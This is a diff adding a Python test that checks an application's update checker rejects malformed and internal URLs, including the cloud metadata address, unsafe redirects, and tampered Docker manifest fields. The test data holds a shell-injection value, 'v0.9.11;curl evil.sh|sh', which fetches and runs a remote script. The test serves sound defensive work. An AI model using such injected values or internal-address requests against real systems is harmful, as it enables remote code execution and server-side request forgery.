@@ -193,3 +193,63 @@ def test_system_update_api_rbac_and_persisted_settings(tmp_path):
             ).status_code
             == 403
         )
+
+
+def test_update_checker_blocks_unsafe_redirects_malformed_urls_and_untrusted_docker_fields(tmp_path):
+    from app.update_checker import UpdateChecker
+
+    # 1. Malformed URLs & loopback/private URLs must never raise in constructor
+    for bad_url in (
+        "https://[::1",
+        "https://example.com:99999/latest.json",
+        "https://127.0.0.1/docker/latest.json",
+        "https://169.254.169.254/latest/meta-data/",
+        "https://localhost/docker/latest.json",
+    ):
+        checker = UpdateChecker(
+            engine=None,
+            settings=_docker_settings(tmp_path / "bad", update_manifest_url=bad_url),
+        )
+        assert checker.configured is False
+
+    # 2. Redirect to HTTP or private IP must be blocked BEFORE any second request is made
+    for unsafe_target in ("http://dl.20190415.cloud/docker/latest.json", "https://127.0.0.1/evil.json"):
+        seen_urls: list[str] = []
+
+        def redirect_handler(request: httpx.Request) -> httpx.Response:
+            seen_urls.append(str(request.url))
+            return httpx.Response(302, headers={"Location": unsafe_target})
+
+        checker = UpdateChecker(
+            engine=None,
+            settings=_docker_settings(tmp_path / "redir"),
+            http_client_factory=lambda: httpx.AsyncClient(
+                transport=httpx.MockTransport(redirect_handler),
+                follow_redirects=False,
+            ),
+            manual_cooldown_seconds=0.0,
+        )
+        res = asyncio.run(checker.check_now(manual=True))
+        assert res["status"] == "error"
+        assert len(seen_urls) == 1
+
+    # 3. Reject untrusted image repo or tampered stableTag (shell injection prevention)
+    for bad_fields in (
+        {"image": "evil.registry/attacker/img"},
+        {"stableTag": "v0.9.11;curl evil.sh|sh"},
+        {"stableTag": "v9.9.9"},
+    ):
+        bad_manifest = _valid_docker_manifest("0.9.11")
+        bad_manifest.update(bad_fields)
+        checker = UpdateChecker(
+            engine=None,
+            settings=_docker_settings(tmp_path / "tampered"),
+            http_client_factory=lambda m=bad_manifest: httpx.AsyncClient(
+                transport=httpx.MockTransport(lambda _r: httpx.Response(200, json=m)),
+                follow_redirects=False,
+            ),
+            manual_cooldown_seconds=0.0,
+        )
+        res = asyncio.run(checker.check_now(manual=True))
+        assert res["status"] == "error"
+        assert res["updateAvailable"] is False
